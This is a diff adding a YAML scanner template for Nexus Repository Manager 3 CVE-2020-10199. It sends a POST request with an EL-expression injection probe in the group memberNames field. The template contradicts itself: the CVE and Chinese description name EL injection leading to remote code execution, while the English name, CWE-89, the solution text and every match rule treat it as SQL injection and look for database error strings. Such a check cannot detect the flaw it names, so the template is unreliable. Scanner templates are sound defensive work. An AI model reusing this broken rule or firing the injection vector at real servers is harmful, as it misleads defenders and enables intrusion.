@@ -1,0 +1,100 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2569
+CVEId: CVE-2020-10199
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /service/rest/beta/repositories/go/group
+    Headers: |-
+      X-Nexus-UI: true
+      NX-ANTI-CSRF-TOKEN: 0.9514072635504696
+      Content-Type: application/json
+    PostData: |-
+      {
+      "name": "internal",
+      "online": true,
+      "storage": {
+      "blobStoreName": "default",
+      "strictContentTypeValidation": true
+      },
+      "group": {
+      "memberNames": ["$\\A{233*233*233}"]
+      }
+      }
+    AdditionalParams: ""
+    Remark: 探测请求：注入向量触发数据库报错
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      XPATH syntax error
+      You have an error in your SQL syntax
+      SQL syntax
+      MySQLSyntaxErrorException
+      com.mysql.jdbc.exceptions
+      MariaDB
+      Unclosed quotation mark
+      quoted string not properly terminated
+      Microsoft OLE DB Provider for SQL Server
+      ODBC SQL Server Driver
+      ORA-01756
+      ORA-00933
+      ORA-00936
+      java.sql.SQLException
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 70
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - java
+Tech:
+  - nexus
+Tags:
+  - rce
+  - csrf
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Nexus Repository Manager 3 group 远程命令执行漏洞 CVE-2020-10199
+    Description: |-
+      Nexus Repository Manager 3 是一款软件仓库，可以用来存储和分发Maven、NuGET等软件源仓库。其3.21.1及之前版本中，存在一处任意EL表达式注入漏洞。 参考链接： + https://support.sonatype.com/hc/en-us/articles/360044882533-CVE-2020-10199-Nexus-Repository-Manager-3-Remote-Code-Execution-2020-03-31 + https://github.com/threedr3am/learnjavabug/blob/93d57c4283/nexus/CVE-2020-10199/README.md + https://github.com/jas502n/CVE-2020-10199
+      注入向量触发数据库报错，响应命中任一数据库错误特征即判定；只触发报错。
+      自定义错误页/统一异常处理会漏报；特征串误现于正常页面时可能误报，命中后建议复核。
+    Solution: 使用参数化查询/预编译语句；对输入做类型与格式校验；数据库账号最小权限；升级官方修复版本。
+    AffectedProducts: plain app="Nexus-Repository-Manager"
+  en:
+    Name: Nexus SQL Injection (Error Signature)
+    Description: |-
+      Injects a vector that triggers a database error; any database-error signature in the response confirms it. Error probing only.
+      Misses behind custom error pages or unified exception handling; review after a hit.
+    Solution: Use parameterized queries/prepared statements; validate input types; least-privilege DB accounts; upgrade to the official fixed version.
+    AffectedProducts: Nexus
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://nvd.nist.gov/vuln/detail/CVE-2020-10199
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
